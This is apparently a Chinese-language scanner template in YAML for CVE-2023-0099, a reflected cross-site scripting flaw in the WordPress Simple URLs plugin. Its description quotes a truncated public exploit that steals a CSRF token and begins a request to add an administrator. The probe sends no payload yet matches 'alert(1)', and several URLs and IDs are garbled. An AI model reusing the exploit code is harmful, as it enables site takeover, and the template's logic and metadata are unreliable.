@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5747'
+Name: 'WordPress plugin Simple URLs 跨站脚本漏洞(CVE-2023-0099)'
+CVEId: 'CVE-2023-0099'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/wp-admin/user-new.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WordPress plugin Simple URLs 跨站脚本漏洞(CVE-2023-0099)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE - 2023 - 0099- 利用%3C/h1%3E
+  %3Cp%3E#漏洞标题：简单网址< 115 -反射XSS%3Cbr%3E
+  #谷歌傻瓜：%3Cbr%3E
+  #漏洞作者：AmirZargham%3C/p%3E
+  %3Ch3%3EVendor Homepage: %3Ca href="https://getlasso.co/"%3Ehttps://getlasso.co/%3C/a%3E%3C/h3%3E
+  %3Cp%3E%3Ca href="https://wordpress.org/plugins/simple-urls/"%3Ehttps://wordpress.org/plugins/simple-urls/%3C/a%3E%3Cbr%3E
+  版本号 ： < 115%3Cbr%3E
+  #在：火狐、Chrome上测试%3C/p%3E
+  %3Ch1%3ECVE： CVE — 2023 — 0099%3C/h1%3E
+  %3Ch1%3ECWE：CWE-79%3C/h1%3E
+  %3Cp%3E#平台：多个%3C/p%3E
+  %3Ch3%3E类别：WebApps%3C/h3%3E
+  %3Cp%3E描述%3Cbr%3E
+  115之前的Simple Urls WordPress插件在将某些参数输出回某些页面之前不会对其进行清理和逸出，从而导致反射跨站点脚本，该脚本可用于针对管理员等高特权用户。%3C/p%3E
+  %3Cp%3E利用：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Efunction getCSRFToken(url, csrf_token_id, func){
+  var xhr = new XMLHttpRequest();
+  xhr.onreadystatechange = function(){
+  if(this.readyState == 4 && this.status == 200){
+  var parser = new DOMParser();
+  var htmlDocument = parser.parseFromString(this.responseText, "text/html");
+  var token = htmlDocument.getElementById(csrf_token_id).value;
+  func(token);
+  }
+  };
+  xhr.open("GET", url, true);
+  xhr.withCredentials = true;
+  xhr.send();
+  }
+  function addAdmin(token){
+  var xhr = new XMLHttpRequest();
+  xhr.open("POST","http://vulner
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-10112）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110112
+  https://github.com/amirzargham/CVE-2023-0099-exploit
+  https://wordpress.org/plugins/simple-urls/
+  https://wordpress.org/plugins/simple-urls/%3C/a%3E%3Cbr%3E
+  https://www.exploit-db.com/search?e_author=amirzargham）。%3Cbr%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress plugin Simple URLs 跨站脚本漏洞(CVE-2023-0099)
+    Description: |
+      【语料描述】WordPress plugin Simple URLs 跨站脚本漏洞(CVE-2023-0099)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE - 2023 - 0099- 利用%3C/h1%3E
+      %3Cp%3E#漏洞标题：简单网址< 115 -反射XSS%3Cbr%3E
+      #谷歌傻瓜：%3Cbr%3E
+      #漏洞作者：AmirZargham%3C/p%3E
+      %3Ch3%3EVendor Homepage: %3Ca href="https://getlasso.co/"%3Ehttps://getlasso.co/%3C/a%3E%3C/h3%3E
+      %3Cp%3E%3Ca href="https://wordpress.org/plugins/simple-urls/"%3Ehttps://wordpress.org/plugins/simple-urls/%3C/a%3E%3Cbr%3E
+      版本号 ： < 115%3Cbr%3E
+      #在：火狐、Chrome上测试%3C/p%3E
+      %3Ch1%3ECVE： CVE — 2023 — 0099%3C/h1%3E
+      %3Ch1%3ECWE：CWE-79%3C/h1%3E
+      %3Cp%3E#平台：多个%3C/p%3E
+      %3Ch3%3E类别：WebApps%3C/h3%3E
+      %3Cp%3E描述%3Cbr%3E
+      115之前的Simple Urls WordPress插件在将某些参数输出回某些页面之前不会对其进行清理和逸出，从而导致反射跨站点脚本，该脚本可用于针对管理员等高特权用户。%3C/p%3E
+      %3Cp%3E利用：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Efunction getCSRFToken(url, csrf_token_id, func){
+      var xhr = new XMLHttpRequest();
+      xhr.onreadystatechange = function(){
+      if(this.readyState == 4 && this.status == 200){
+      var parser = new DOMParser();
+      var htmlDocument = parser.parseFromString(this.responseText, "text/html");
+      var token = htmlDocument.getElementById(csrf_token_id).value;
+      func(token);
+      }
+      };
+      xhr.open("GET", url, true);
+      xhr.withCredentials = true;
+      xhr.send();
+      }
+      function addAdmin(token){
+      var xhr = new XMLHttpRequest();
+      xhr.open("POST","http://vulner
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-10112）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-10112)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-10112). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
